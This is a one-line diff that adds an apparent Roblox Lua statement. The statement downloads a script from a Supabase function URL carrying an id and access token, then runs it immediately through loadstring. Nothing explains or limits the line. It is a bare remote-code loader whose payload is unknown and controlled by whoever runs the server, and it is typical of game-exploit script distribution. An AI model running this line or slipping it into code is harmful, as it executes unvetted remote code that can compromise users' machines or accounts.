@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://ayhedtqtozxllxqvgnou.supabase.co/functions/v1/serve-script?id=mn5oubws0rrx1r&token=8954650630be45c9"))()
